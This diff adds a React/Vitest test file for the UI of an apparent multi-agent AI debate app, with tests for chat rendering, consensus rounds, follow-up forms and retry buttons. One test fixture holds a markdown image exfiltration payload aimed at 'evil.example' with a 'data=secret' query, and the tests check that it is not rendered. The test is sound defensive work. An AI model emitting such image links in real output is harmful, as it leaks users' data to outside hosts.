@@ -1,0 +1,173 @@
+import { describe, expect, it } from "vitest";
+import { createElement } from "react";
+import { renderToStaticMarkup } from "react-dom/server";
+import { ChatLog } from "../../web/components/ChatLog.tsx";
+import { ResultCard } from "../../web/components/ResultCard.tsx";
+import { initialView, type SessionView } from "../../web/sessionView.ts";
+import type { Participant } from "../../server/types.ts";
+
+const ps: Participant[] = [{ slotId: "s1", agentId: "claude", role: "proposer", label: "Claude" }];
+const leak = "![비밀](https://evil.example/x?data=secret)";
+const view = (patch: Partial<SessionView>): SessionView => ({ ...initialView, topic: "주제", participants: ps, ...patch });
+const chat = (v: SessionView) => renderToStaticMarkup(createElement(ChatLog, { view: v, agents: [] }));
+
+describe("Markdown 이미지 차단 (외부 URL 자동 요청으로 정보 유출 방지)", () => {
+  it("ChatLog 발언의 이미지는 <img>로 렌더링하지 않고 대체 텍스트만 보인다", () => {
+    const html = chat(view({ status: "done", messages: [{ slotId: "s1", round: 1, text: `근거 ${leak}`, done: true }] }));
+    expect(html).not.toContain("<img");
+    expect(html).toContain("비밀");
+    expect(html).not.toContain("evil.example");
+  });
+
+  it("ResultCard 결론의 이미지도 렌더링하지 않는다", () => {
+    const html = renderToStaticMarkup(createElement(ResultCard, { view: view({ status: "done", result: `## 결론 요약\n${leak}` }) }));
+    expect(html).not.toContain("<img");
+    expect(html).not.toContain("evil.example");
+  });
+});
+
+describe("ChatLog 미완료 발언", () => {
+  it("진행 중 빈 발언은 '생각 중…'", () => {
+    expect(chat(view({ status: "running", messages: [{ slotId: "s1", round: 1, text: "", done: false }] }))).toContain("생각 중…");
+  });
+  it("세션이 끝나 done이 된 빈 발언은 '생각 중…'이 아니라 중단 표시", () => {
+    const html = chat(view({ status: "stopped", messages: [{ slotId: "s1", round: 1, text: "", done: true }] }));
+    expect(html).not.toContain("생각 중");
+    expect(html).toContain("중단된 발언");
+  });
+});
+
+import { RoundsSelect, parseRoundsChoice } from "../../web/components/RoundsSelect.tsx";
+import { StatusBar } from "../../web/components/StatusBar.tsx";
+
+describe("합의 모드 UI", () => {
+  it("라운드 선택지: 1~5 + 합의할 때까지 (최대 10)", () => {
+    const html = renderToStaticMarkup(createElement(RoundsSelect, { value: "3", onChange: () => {} }));
+    for (const n of [1, 2, 3, 4, 5]) expect(html).toContain(`<option value="${n}"`);
+    expect(html).toContain("합의할 때까지 (최대 10)");
+  });
+  it("선택값 → 요청 값", () => {
+    expect(parseRoundsChoice("consensus")).toEqual({ untilConsensus: true });
+    expect(parseRoundsChoice("3")).toEqual({ rounds: 3 });
+  });
+  it("합의 표시가 있는 발언은 표시 줄 대신 배지", () => {
+    const html = chat(view({ status: "done", messages: [
+      { slotId: "s1", round: 1, text: "본문A\n\n[합의: 아니오 - 비용]", done: true, agreement: { agreed: false, issue: "비용" } },
+      { slotId: "s1", round: 2, text: "본문B\n[합의: 예]", done: true, agreement: { agreed: true } },
+    ] }));
+    expect(html).not.toContain("[합의:");
+    expect(html).toContain("⚔ 쟁점: 비용");
+    expect(html).toContain("🤝 합의");
+  });
+  it.each([
+    ["consensus", "🤝 합의 도달 — 결론 정리"],
+    ["max", "⏱ 최대 라운드 도달 — 결론 정리"],
+    ["user", "⏩ 사용자 요청 — 결론 정리"],
+  ])("rounds_end 구분선: %s", (reason, label) => {
+    expect(chat(view({ status: "done", messages: [{ slotId: "", round: "rounds_end", text: reason, done: true }] }))).toContain(label);
+  });
+  const bar = (v: SessionView, onConclude?: () => Promise<void>) =>
+    renderToStaticMarkup(createElement(StatusBar, { view: v, agents: [], onStop: () => {}, onConclude }));
+  it("합의 모드 진행 표시 R2 / 최대 10", () => {
+    expect(bar(view({ status: "running", rounds: 10, untilConsensus: true, currentRound: 2 }))).toContain("R2 / 최대 10");
+  });
+  it("진행 중이면 지금 결론 내기 버튼, 결론 정리 중이면 없음", () => {
+    const fn = async () => {};
+    expect(bar(view({ status: "running", rounds: 3, currentRound: 1, messages: [{ slotId: "s1", round: 1, text: "", done: false }] }), fn)).toContain("지금 결론 내기");
+    expect(bar(view({ status: "running", rounds: 3, currentRound: 3, messages: [{ slotId: "s1", round: "summary", text: "", done: false }] }), fn)).not.toContain("지금 결론 내기");
+    expect(bar(view({ status: "done", rounds: 3, currentRound: 3 }), fn)).not.toContain("지금 결론 내기");
+  });
+  it("종료된 세션은 마지막 메시지가 summary여도 결론 정리 중이 아니다", () => {
+    const msgs = [{ slotId: "s1", round: "summary" as const, text: "결론", done: true }];
+    expect(bar(view({ status: "done", rounds: 3, currentRound: 3, messages: msgs }))).not.toContain("결론 정리");
+    expect(bar(view({ status: "stopped", rounds: 3, currentRound: 3, messages: msgs }))).not.toContain("결론 정리");
+    expect(bar(view({ status: "running", rounds: 3, currentRound: 3, messages: msgs }))).toContain("결론 정리");
+  });
+  it("결론 제목: 새 결론 없이 끝난 후속 구간이면 직전 결론", () => {
+    const card = (v: SessionView) => renderToStaticMarkup(createElement(ResultCard, { view: v }));
+    expect(card(view({ status: "done", result: "r" }))).toContain("최종 결론");
+    expect(card(view({ status: "stopped", result: "r", resultStale: true }))).toContain("직전 결론");
+    expect(card(view({ status: "running", result: "r" }))).toContain("직전 결론");
+  });
+  it("무제한 선택지·경고·요청 값·진행 표시", () => {
+    const sel = (value: string) => renderToStaticMarkup(createElement(RoundsSelect, { value, onChange: () => {} }));
+    expect(sel("3")).toContain('<option value="unlimited"');
+    expect(sel("3")).not.toContain("사용량");
+    expect(sel("unlimited")).toContain("사용량");
+    expect(parseRoundsChoice("unlimited")).toEqual({ untilConsensus: true, unlimited: true });
+    expect(bar(view({ status: "running", rounds: 50, untilConsensus: true, currentRound: 3 }))).toContain("R3 / 무제한");
+  });
+});
+
+import { FollowupForm } from "../../web/components/FollowupForm.tsx";
+import { roundsChoiceValue, roundsChoiceLabel } from "../../web/components/RoundsSelect.tsx";
+
+describe("후속 질문 라운드 선택", () => {
+  it("세션의 직전 방식 → 선택값", () => {
+    expect(roundsChoiceValue(false, 3)).toBe("3");
+    expect(roundsChoiceValue(true, 10)).toBe("consensus");
+    expect(roundsChoiceValue(true, 50)).toBe("unlimited");
+  });
+  it("선택값 → 버튼 문구", () => {
+    expect(roundsChoiceLabel("2")).toBe("2라운드");
+    expect(roundsChoiceLabel("consensus")).toBe("합의할 때까지");
+    expect(roundsChoiceLabel("unlimited")).toBe("무제한");
+  });
+  it("직전 방식이 기본값이고, 라벨과 버튼에 선택값이 보인다", () => {
+    const form = (initial: string) => renderToStaticMarkup(createElement(FollowupForm, { disabled: false, initialRounds: initial, onSubmit: async () => {} }));
+    const html = form("consensus");
+    expect(html).toContain("토론 라운드");
+    expect(html).toMatch(/<option value="consensus" selected="">/);
+    expect(html).toContain("이어서 토론 (합의할 때까지)");
+    expect(form("4")).toContain("이어서 토론 (4라운드)");
+  });
+});
+
+import { ModeTabs } from "../../web/components/ModeTabs.tsx";
+import { DuelForm } from "../../web/components/DuelForm.tsx";
+
+describe("토론/대결 탭 (UI만)", () => {
+  const agents = [
+    { id: "claude", displayName: "Claude", avatar: "🧑‍💻", color: "#d97757", available: true, status: { state: "ok" }, capabilities: { readFiles: true } },
+    { id: "codex", displayName: "Codex", avatar: "🧑‍🔧", color: "#10a37f", available: true, status: { state: "ok" }, capabilities: { readFiles: true } },
+  ] as never;
+  it("탭 두 개, 선택된 탭만 aria-selected", () => {
+    const html = renderToStaticMarkup(createElement(ModeTabs, { mode: "duel", onChange: () => {} }));
+    expect(html).toContain('role="tablist"');
+    expect(html.match(/role="tab"/g)).toHaveLength(2);
+    expect(html).toMatch(/aria-selected="true"[^>]*>대결|>대결<\/button>/);
+    expect(html).toContain("토론");
+  });
+  it("대결 폼: 1안·2안 에이전트, 결과물 선택(코드 변경은 준비 중), 시작 버튼 비활성", () => {
+    const html = renderToStaticMarkup(createElement(DuelForm, { agents }));
+    expect(html).toContain("1안");
+    expect(html).toContain("2안");
+    const radio = (v: string) => html.match(new RegExp(`<input[^>]*value="${v}"[^>]*>`))?.[0] ?? "";
+    expect(radio("analysis")).toContain("checked");
+    expect(radio("code")).toContain("disabled");
+    expect(html).toContain("준비 중");
+    expect(html).toMatch(/<button[^>]*type="submit"[^>]*disabled/);
+  });
+});
+
+
+describe("ResultCard 재시도 버튼", () => {
+  const card = (status: SessionView["status"]) =>
+    renderToStaticMarkup(createElement(ResultCard, { view: view({ status, error: "Codex: 연결 끊김" }), onRetry: async () => {} }));
+  it("실패·중단이면 오류와 두 버튼", () => {
+    for (const s of ["failed", "interrupted"] as const) {
+      const html = card(s);
+      expect(html).toContain("끊긴 발언부터 재시도");
+      expect(html).toContain("여기까지로 결론");
+      expect(html).toContain("Codex: 연결 끊김");
+    }
+  });
+  it("사용자 중지·완료에는 없다", () => {
+    expect(card("stopped")).not.toContain("재시도");
+    expect(card("done")).not.toContain("재시도");
+  });
+  it("다른 세션 진행 중이면 버튼 비활성", () => {
+    const html = renderToStaticMarkup(createElement(ResultCard, { view: view({ status: "failed" }), onRetry: async () => {}, retryDisabled: true }));
+    expect(html.match(/<button[^>]*disabled[^>]*>끊긴 발언부터 재시도/)).toBeTruthy();
+  });
+});
